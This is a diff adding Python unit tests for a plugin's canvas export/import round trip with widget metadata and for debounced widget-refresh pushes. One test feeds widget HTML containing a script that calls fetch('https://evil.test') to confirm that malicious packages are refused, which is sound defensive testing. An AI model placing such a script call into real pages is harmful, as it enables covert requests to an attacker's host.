@@ -1450,6 +1450,86 @@ class WidgetAuthoringToolsTest(unittest.TestCase):
         self.assertIn("- widget 2x2, light:", words)
         self.assertIn("- widget 2x2, dark:", words)
 
+    def test_canvas_transfer_export_import_round_trip_with_widget(self) -> None:
+        from plugin import canvas_transfer
+
+        canvases.write(
+            self.path,
+            self.canvas_id,
+            html=PAGE,
+            widget_html=WIDGET_HTML,
+            widget_meta={"sizes": ["2x2", "4x2"], "default_size": "2x2", "refresh_minutes": 60},
+        )
+        exported = json.loads(canvas_transfer.export(self.path, self.canvas_id, data=False))
+        self.assertIn("widget", exported)
+        self.assertEqual(exported["widget"]["html"], WIDGET_HTML)
+        self.assertEqual(
+            exported["widget"]["meta"],
+            {"sizes": ["2x2", "4x2"], "default_size": "2x2", "refresh_minutes": 60},
+        )
+
+        imported = canvas_transfer.import_(
+            self.path,
+            bot_id="bot-1",
+            package=exported,
+            plugin_version=canvas_transfer.FORMAT_PLUGIN,
+        )
+        self.assertTrue(imported["has_widget"])
+        self.assertEqual(imported["widget"], exported["widget"]["meta"])
+        self.assertTrue(imported["foreign"])
+        fetched = canvases.current(self.path, imported["id"], documents=False)
+        self.assertEqual(fetched["widget_html"], WIDGET_HTML)
+
+        # Malicious widget HTML is refused before any canvas is created.
+        bad_package = {
+            **exported,
+            "widget": {"html": "<!doctype html><script>fetch('https://evil.test')</script>"},
+        }
+        with self.assertRaises(canvases.CanvasError):
+            canvas_transfer.read(bad_package, canvas_transfer.FORMAT_PLUGIN)
+
+        # Backwards-compatible: package without a widget field imports cleanly.
+        plain_package = {k: v for k, v in exported.items() if k != "widget"}
+        plain = canvas_transfer.import_(
+            self.path,
+            bot_id="bot-1",
+            package=plain_package,
+            plugin_version=canvas_transfer.FORMAT_PLUGIN,
+        )
+        self.assertFalse(plain["has_widget"])
+
+    def test_widget_refresh_push_debounces_and_sends_latest_version(self) -> None:
+        import time
+
+        from plugin import link, push
+
+        calls: list[tuple] = []
+
+        def fake_call(site: str, method: str, route: str, *, token: str, body: dict):
+            calls.append((site, method, route, token, body))
+            return {"sent": 1, "failed": 0}
+
+        # Unlinked profile returns False without scheduling.
+        with mock.patch.object(push, "_link_state", return_value=None):
+            self.assertFalse(push.widget_refresh(self.path, self.canvas_id, version=1, delay=0.02))
+
+        state = {"site": "https://hermesgots.dev", "token": "mh_test"}
+        with (
+            mock.patch.object(push, "_link_state", return_value=state),
+            mock.patch.object(link, "call", side_effect=fake_call),
+        ):
+            self.assertTrue(push.widget_refresh(self.path, self.canvas_id, version=1, delay=0.05))
+            self.assertTrue(push.widget_refresh(self.path, self.canvas_id, version=2, delay=0.05))
+            self.assertTrue(push.widget_refresh(self.path, self.canvas_id, version=3, delay=0.05))
+            time.sleep(0.15)
+
+        self.assertEqual(len(calls), 1)
+        site, method, route, token, body = calls[0]
+        self.assertEqual((site, method, route, token), ("https://hermesgots.dev", "POST", "push/widget-refresh", "mh_test"))
+        self.assertEqual(body["canvas_id"], self.canvas_id)
+        self.assertEqual(body["version"], 3)
+        self.assertIsInstance(body["at"], int)
+
 
 if __name__ == "__main__":
     unittest.main()
